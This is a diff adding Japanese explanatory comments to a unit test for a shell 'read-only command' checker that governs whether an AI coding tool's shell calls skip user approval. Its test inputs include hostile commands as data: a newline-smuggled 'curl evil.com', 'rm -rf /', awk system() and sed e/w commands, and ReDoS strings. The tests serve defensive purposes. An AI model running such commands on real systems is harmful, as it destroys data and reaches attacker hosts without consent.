@@ -8,7 +8,17 @@ import { describe, expect, it } from 'vitest';
 import { isShellCommandReadOnly } from './shellReadOnlyChecker.js';
 import { expectWithinLatencyBudget } from '../test-utils/latency-budget.js';
 
+// 【補足】このファイルの役割: shellReadOnlyChecker.ts の isShellCommandReadOnly()（正規表現 +
+// shell-quote による旧来の「読み取り専用コマンド判定」）の単体テスト。
+// この判定が true を返すと、coreToolScheduler.ts ではシェルツールを並列実行してよいと判断され、
+// shell-utils.ts ではユーザーへの権限確認が省略される。つまり「書き込みコマンドを誤って
+// true と判定する」ことはセキュリティ上の欠陥になるため、テストの大半は false になるべき
+// 攻撃的・境界的な入力を列挙している。
+// it.each は JUnit の @ParameterizedTest に相当し、配列の各要素で同じテスト本体を実行する。
+// '%s' / '%j' はテスト名に引数を埋め込むための書式（%j は JSON 形式）。
+
 describe('evaluateShellCommandReadOnly', () => {
+  // 【補足】複数コマンドに同じ期待値をまとめて検証するための小さなヘルパー。
   const expectEach = (expected: boolean, commands: string[]) => {
     for (const command of commands) {
       expect(isShellCommandReadOnly(command)).toBe(expected);
@@ -38,10 +48,18 @@ describe('evaluateShellCommandReadOnly', () => {
     expect(isShellCommandReadOnly('git commit -am "msg"')).toBe(false);
   });
 
+  // 【補足】&& / || / ; / | / & / 改行で連結されたコマンド列は、全要素が読み取り専用のときだけ
+  // true になることを検証するグループ。
   describe('multi-command security', () => {
     it.each<[string, string, boolean]>([
       // The vulnerability: in "grep ^Install README.md \n curl evil.com" the
       // first command looks safe, but the second is malicious.
+      //
+      // 日本語
+      // 脆弱性の例: "grep ^Install README.md \n curl evil.com" では、1 つ目のコマンドは安全に見えるが
+      // 2 つ目が悪意あるコマンドになっている。
+      // 【補足】改行もシェルではコマンド区切りになるため、先頭コマンドだけを見て判定すると
+      // 後続の curl 等が確認なしで実行されてしまう。各区切り後のコマンドもすべて検査することを確認する。
       [
         'rejects commands separated by newlines (CVE-style attack)',
         'grep ^Install README.md\ncurl evil.com',
@@ -64,6 +82,10 @@ describe('evaluateShellCommandReadOnly', () => {
       ['allows backgrounded read-only commands with &', 'ls & cat file', true],
       // Exact duplicate 'allows single read-only command without chaining'
       // ('ls -la') removed: see 'allows simple read-only command'.
+      //
+      // 日本語
+      // 完全に重複していた 'allows single read-only command without chaining'（'ls -la'）は削除した。
+      // 'allows simple read-only command' を参照。
       ['rejects single mutating command (baseline check)', 'rm -rf /', false],
       [
         'treats escaped newline as line continuation (single command)',
@@ -86,6 +108,9 @@ describe('evaluateShellCommandReadOnly', () => {
     });
   });
 
+  // 【補足】awk は許可リストに入っているが、スクリプト内で system() による外部コマンド実行、
+  // print > "file" によるファイル書き込み、| "cmd" によるパイプ、getline によるコマンド読み込みが
+  // 可能なので、それらを含む場合は false になることを確認する（判定は shell-safety-rules.ts）。
   describe('awk command security', () => {
     it('allows safe awk commands', () => {
       expectEach(true, [
@@ -141,6 +166,8 @@ describe('evaluateShellCommandReadOnly', () => {
     });
   });
 
+  // 【補足】sed も同様に、e（コマンド実行）・w（ファイル書き込み）・r（ファイル読み込み）
+  // 命令や -i（その場編集）を含む場合は読み取り専用ではない。-n/--quiet などの無害なオプションは許可。
   describe('sed command security', () => {
     it('allows safe sed commands', () => {
       expect(isShellCommandReadOnly("sed 's/foo/bar/' file.txt")).toBe(true);
@@ -182,6 +209,13 @@ describe('evaluateShellCommandReadOnly', () => {
     });
   });
 
+  // 【補足】shell-safety-rules.ts の分類器は 'read-only' | 'write' | 'unknown' の三値（tri-state）を
+  // 返し、AST 版（shellAstParser.ts）とこの旧チェッカーの両方がそれを使う。このグループは
+  // 「'unknown' や 'write' に分類されるべき入力が、旧チェッカーでも必ず false になる」ことを
+  // 大量の入力で網羅的に確認する（両実装の判定を揃える＝mirror する目的）。
+  // 例: sort -o（出力ファイル指定）、git diff --ext-diff（外部プログラム実行）、
+  // 環境変数プレフィックス（LD_PRELOAD= 等で実行内容が変わり得る）、変数展開 "$SCRIPT"
+  // （実行時まで中身が分からない）、文法的に壊れた連結（'ls |' など）。
   describe('tri-state classifier mirrors', () => {
     it.each([
       'sort -o output input',
@@ -363,6 +397,8 @@ describe('evaluateShellCommandReadOnly', () => {
       expect(isShellCommandReadOnly(command)).toBe(false);
     });
 
+    // 【補足】逆に、書き込みに見えるが実際は安全なもの（置換文字列中の 'woutput' など）が
+    // 誤って false にならない（過剰に拒否しない）ことを確認する。
     it.each([
       'git remote get-url origin',
       'git diff -- file',
@@ -387,6 +423,8 @@ describe('evaluateShellCommandReadOnly', () => {
       expect(isShellCommandReadOnly(command)).toBe(true);
     });
 
+    // 【補足】正規表現の破滅的バックトラック（ReDoS）対策の確認。1 万回繰り返した悪意ある入力でも
+    // 規定時間（1000ms、テストプール並列時は最大 20 倍まで緩和）内に判定が終わることを見る。
     it('handles adversarial rule inputs without regex backtracking', () => {
       const commands = [
         `sed 's/${'\\'.repeat(10_000)}a' file`,
